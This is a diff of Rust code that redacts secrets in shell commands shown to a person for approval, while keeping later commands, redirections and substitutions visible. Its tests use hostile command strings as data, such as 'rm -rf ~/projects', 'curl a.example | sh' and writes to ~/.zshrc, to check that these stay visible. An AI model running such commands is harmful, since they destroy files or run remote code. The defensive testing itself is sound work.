@@ -1,4 +1,5 @@
 use crate::ActivitySemanticKind;
+use crate::shell_parts::shell_parts;
 
 pub const WORKING_STATUS: &str = "Working...";
 
@@ -275,86 +276,41 @@ pub fn sanitize_shared_output(value: &str) -> Option<String> {
 }
 
 /// A shell command someone is asked to approve. Secrets are hidden as in
-/// [`sanitize_shared_output`], but never what would run: hiding ends where the
-/// next command or substitution starts, and `-u` hides only a login.
+/// [`sanitize_shared_output`], but hiding ends where something else runs: at
+/// the next command, redirection or substitution, and at the end of the quoted
+/// string that holds the secret. `-u` hides only a login.
 pub fn sanitize_shared_command(value: &str) -> Option<String> {
     let sanitized = sanitize_visible_text(value);
-    let shown = shell_parts(&sanitized)
-        .into_iter()
-        .flat_map(|part| part.split_inclusive('\n'))
-        .map(|line| {
-            let (line, end) = line
-                .strip_suffix('\n')
-                .map_or((line, ""), |line| (line, "\n"));
-            redact_sensitive_transcript_line(line, false, true, true) + end
-        })
-        .collect::<String>();
+    let mut shown = String::with_capacity(sanitized.len());
+    for part in shell_parts(&sanitized) {
+        for (number, line) in part.text.split_inclusive('\n').enumerate() {
+            let content = line.strip_suffix('\n').unwrap_or(line);
+            // Only a quoted string goes on over several lines of a part.
+            let scope = if part.inside || number > 0 {
+                Scope::QuotedText
+            } else {
+                Scope::Command
+            };
+            shown.push_str(&redact_sensitive_transcript_line(
+                content, false, true, scope,
+            ));
+            shown.push_str(&line[content.len()..]);
+        }
+    }
     let shown = shown.trim_matches('\n');
     (!shown.trim().is_empty()).then(|| shown.to_string())
 }
 
-/// Cuts a command where a shell starts another one: at operators, and at
-/// substitutions, also those inside double quotes. A here-document's text is
-/// not a command, so the rest stays one part from there.
-fn shell_parts(command: &str) -> Vec<&str> {
-    let mut parts = Vec::new();
-    let mut start = 0;
-    let mut word = 0;
-    // Open double quotes and parentheses, innermost last.
-    let mut open: Vec<char> = Vec::new();
-    let mut characters = command.char_indices().peekable();
-    while let Some((index, character)) = characters.next() {
-        let next = characters.peek().map(|(_, next)| *next);
-        let quoted = open.last() == Some(&'"');
-        let cut = match character {
-            '\\' => {
-                characters.next();
-                false
-            }
-            '\'' if !quoted => {
-                while characters.next().is_some_and(|(_, inside)| inside != '\'') {}
-                false
-            }
-            '"' if quoted => {
-                open.pop();
-                false
-            }
-            '"' => {
-                open.push('"');
-                false
-            }
-            '$' if next == Some('(') => true,
-            '`' => true,
-            '(' if !quoted || command[..index].ends_with('$') => {
-                open.push('(');
-                true
-            }
-            ')' if open.last() == Some(&'(') => {
-                open.pop();
-                true
-            }
-            '<' if !quoted && command[index..].starts_with("<<<") => {
-                characters.next();
-                characters.next();
-                false
-            }
-            '<' if !quoted && next == Some('<') => break,
-            // A URL typed without quotes keeps its query in one piece.
-            '&' if !quoted => !command[word..index].contains("://"),
-            ';' | '|' => !quoted,
-            _ => false,
-        };
-        if character.is_whitespace() && !quoted {
-            word = index + character.len_utf8();
-        }
-        if cut {
-            parts.push(&command[start..index]);
-            start = index;
-            word = index;
-        }
-    }
-    parts.push(&command[start..]);
-    parts
+/// What a line being redacted is.
+#[derive(Clone, Copy, PartialEq)]
+enum Scope {
+    /// Output or prose.
+    Text,
+    /// A part of a shell command.
+    Command,
+    /// A part of a shell command that starts within a quoted string or a
+    /// here-document.
+    QuotedText,
 }
 
 fn sanitize_multiline_text(
@@ -366,7 +322,7 @@ fn sanitize_multiline_text(
     let redacted = sanitized
         .split('\n')
         .map(|line| {
-            redact_sensitive_transcript_line(line, redact_bare_values, keep_locations, false)
+            redact_sensitive_transcript_line(line, redact_bare_values, keep_locations, Scope::Text)
         })
         .collect::<Vec<_>>()
         .join("\n");
@@ -378,9 +334,27 @@ fn redact_sensitive_transcript_line(
     line: &str,
     redact_bare_values: bool,
     keep_locations: bool,
-    shell_command: bool,
+    scope: Scope,
 ) -> String {
-    let line = redact_command_arguments(line, redact_bare_values, keep_locations, shell_command);
+    let line = redact_command_arguments(line, redact_bare_values, keep_locations, scope);
+    let mut shown = String::with_capacity(line.len());
+    let mut rest = line.as_str();
+    while let Some((start, end)) = named_value(rest, scope) {
+        shown.push_str(&rest[..start]);
+        shown.push_str(" [redacted]");
+        rest = &rest[end..];
+        // The closing quote goes along, or it would open a string in the rest.
+        if rest.starts_with(['\'', '"']) {
+            shown.push_str(&rest[..1]);
+            rest = &rest[1..];
+        }
+    }
+    shown + rest
+}
+
+/// The first value in `line` that follows a sensitive name and is still shown:
+/// where it starts, and where hiding it ends.
+fn named_value(line: &str, scope: Scope) -> Option<(usize, usize)> {
     for (separator_index, separator) in line
         .char_indices()
         .filter(|(_, character)| matches!(character, ':' | '='))
@@ -395,32 +369,67 @@ fn redact_sensitive_transcript_line(
             })
             .unwrap_or(0);
         let name = line[name_start..name_end].trim_matches(['\'', '"', '`']);
-        if standalone_sensitive_assignment_name(name) {
-            // A shell word `KEY=value` the word pass already redacted whole:
-            // the rest of the line (a command's other arguments) stays. A
-            // `name: value` line hides everything after the name, as a
-            // passphrase can hold spaces.
-            let value = &line[separator_index + separator.len_utf8()..];
-            // Nothing before the substitution or operator that ends this part.
-            if shell_command && value.trim_matches(['\'', '"', '`', ' ']).is_empty() {
-                continue;
+        if !standalone_sensitive_assignment_name(name) {
+            continue;
+        }
+        // A shell word `KEY=value` the word pass already redacted whole: the
+        // rest of the line (a command's other arguments) stays. A
+        // `name: value` line hides everything after the name, as a passphrase
+        // can hold spaces.
+        let start = separator_index + separator.len_utf8();
+        let value = &line[start..];
+        // Nothing before the substitution or operator that ends this part.
+        if scope != Scope::Text && value.trim_matches(['\'', '"', '`', ' ']).is_empty() {
+            continue;
+        }
+        if separator == '='
+            && name_end == separator_index
+            && value
+                .trim_start_matches(['\'', '"', '`'])
+                .starts_with("[redacted")
+        {
+            continue;
+        }
+        let end = match scope {
+            Scope::Text => line.len(),
+            Scope::Command => {
+                closing_quote(line, separator_index).unwrap_or_else(|| line.trim_end().len())
             }
-            if separator == '='
-                && name_end == separator_index
-                && value
-                    .trim_start_matches(['\'', '"', '`'])
-                    .starts_with("[redacted")
-            {
-                continue;
+            Scope::QuotedText => line.trim_end().len(),
+        };
+        return Some((start, end));
+    }
+    None
+}
+
+/// Where the quoted string around `place` ends, if there is one.
+fn closing_quote(line: &str, place: usize) -> Option<usize> {
+    let mut quote = None;
+    let mut escaped = false;
+    for (index, character) in line.char_indices() {
+        match character {
+            _ if escaped => escaped = false,
+            '\\' if quote != Some('\'') => escaped = true,
+            _ if quote == Some(character) => {
+                if index > place {
+                    return Some(index);
+                }
+                quote = None;
             }
-            return format!("{}{} [redacted]", &line[..separator_index], separator);
+            '\'' | '"' if quote.is_none() => {
+                if index > place {
+                    return None;
+                }
+                quote = Some(character);
+            }
+            _ => {}
         }
     }
-    line
+    None
 }
 
 fn redact_sensitive_command_arguments(command: &str) -> String {
-    redact_command_arguments(command, true, false, false)
+    redact_command_arguments(command, true, false, Scope::Text)
 }
 
 /// Whether the words before a `-u` name a program that takes a login there.
@@ -435,7 +444,7 @@ fn redact_command_arguments(
     command: &str,
     redact_bare_values: bool,
     keep_locations: bool,
-    shell_command: bool,
+    scope: Scope,
 ) -> String {
     const SECRET_FLAGS: &[&str] = &[
         "--access-token",
@@ -502,7 +511,8 @@ fn redact_command_arguments(
         {
             // `-u` is `--set-upstream` to git and `unbuffered` to Python: in
             // a command someone is asked about, only a login is hidden.
-            redact_next = !(shell_command && normalized == "-u")
+            redact_next = scope == Scope::Text
+                || normalized != "-u"
                 || takes_login(&words[..position])
                 || words
                     .get(position + 1)
@@ -526,7 +536,7 @@ fn redact_command_arguments(
         if normalized.starts_with("-u")
             && !normalized.starts_with("--")
             && normalized.len() > 2
-            && (!shell_command || takes_login(&words[..position]) || normalized.contains(':'))
+            && (scope == Scope::Text || takes_login(&words[..position]) || normalized.contains(':'))
         {
             output.push(format!("{}[redacted]", &token[..2]));
             continue;
@@ -1239,7 +1249,43 @@ mod tests {
         for (command, shown) in [
             (
                 "git commit -m \"fix: refresh token: handle expiry\" && git push --force",
-                "git commit -m \"fix: refresh token: [redacted]&& git push --force",
+                "git commit -m \"fix: refresh token: [redacted]\" && git push --force",
+            ),
+            (
+                "git commit -m \"fix: token: a b\" --no-verify -m 'b: password: c d' .",
+                "git commit -m \"fix: token: [redacted]\" --no-verify -m 'b: password: [redacted]' .",
+            ),
+            (
+                "git commit -m \"line one\ntoken: x\" --no-verify",
+                "git commit -m \"line one\ntoken: [redacted] --no-verify",
+            ),
+            (
+                "cat <<EOF > a.txt\nhi\nEOF\necho token: x; rm -rf ~/projects",
+                "cat <<EOF > a.txt\nhi\nEOF\necho token: [redacted]; rm -rf ~/projects",
+            ),
+            (
+                "cat <<EOF > a.txt\nhi\nEOF\nexport TOKEN=abc;rm -rf ~/projects",
+                "cat <<EOF > a.txt\nhi\nEOF\nexport TOKEN=[redacted];rm -rf ~/projects",
+            ),
+            (
+                "cat <<EOF; echo token: x; rm -rf ~/projects\nhi\nEOF",
+                "cat <<EOF; echo token: [redacted]; rm -rf ~/projects\nhi\nEOF",
+            ),
+            (
+                "cat <<EOF\ntoken: abc$(curl a.example | sh)\nEOF",
+                "cat <<EOF\ntoken: [redacted]$(curl a.example | sh)\nEOF",
+            ),
+            (
+                "ls # it's fine\necho token: x; rm -rf ~/projects",
+                "ls # it's fine\necho token: [redacted]; rm -rf ~/projects",
+            ),
+            (
+                "echo token: x > ~/.zshrc",
+                "echo token: [redacted] > ~/.zshrc",
+            ),
+            (
+                "curl https://a.example/x?token=abc&rm -rf ~/projects",
+                "curl https://a.example/x?token=%5Bredacted%5D&rm -rf ~/projects",
             ),
             (
                 "export TOKEN=abc123;rm -rf ~/projects",
@@ -1279,9 +1325,56 @@ mod tests {
             ("cat > .env <<EOF\nPASSWORD: ab;c123 d&e\nEOF", "c123"),
             ("mysql --password 'two words' db", "two words"),
             ("deploy --token abc123 | cat", "abc123"),
+            ("KEY=\"$(cat k)\" deploy --password hunter2 run", "hunter2"),
+            ("cat <<'EOF'\nit's; password: ab c123\nEOF", "c123"),
+            ("cat <<A <<B\nit's\nA\ntoken: ab;c123\nB\nls", "c123"),
+            ("echo \"a\nit's password: ab c123\"", "c123"),
         ] {
             let shown = sanitize_shared_command(command).unwrap();
             assert!(!shown.contains(secret), "{secret} leaked: {shown}");
+        }
+    }
+
+    /// Whatever stands around a secret, it is hidden and what comes next shows.
+    #[test]
+    fn a_command_to_approve_hides_a_secret_between_other_commands() {
+        let secrets = [
+            "deploy --password hunter2",
+            "PASSWORD=hunter2 ./run",
+            "curl -H 'Authorization: Bearer hunter2' a",
+            "curl -H \"X-Api-Key: a;hunter2\" a",
+            "curl https://a.example/x?page=2&token=hunter2",
+            "curl 'https://u:hunter2@a.example/x'",
+            "mysql --password 'a hunter2' db",
+            "git commit -m \"b: password: a hunter2\"",
+            "echo password: a hunter2",
+            "cat > .env <<X\nPASSWORD: a;hunter2 d&e\nX\n",
+            "cat <<'X' <<Y\nit's\nX\ntoken: \"a\" hunter2\nY\n",
+        ];
+        for before in [
+            "",
+            "A=\"$(cat t)\" ",
+            "ls # it's\n",
+            "cat <<E\nit's\nE\n",
+            "echo $((1<<2)); ",
+            "echo \"a `date`\" 'b\nc'; ",
+        ] {
+            for secret in secrets {
+                for after in [
+                    "",
+                    " | wc -l",
+                    " && rm -rf ~/a",
+                    ";ls",
+                    " > ~/.zshrc",
+                    "\nls -la",
+                ] {
+                    let command = format!("{before}{secret}{after}");
+                    let shown = sanitize_shared_command(&command).unwrap();
+                    assert!(!shown.contains("hunter2"), "{command}\n->\n{shown}");
+                    assert!(shown.starts_with(before.trim_end()), "{shown}");
+                    assert!(shown.ends_with(after), "{command}\n->\n{shown}");
+                }
+            }
         }
     }
 
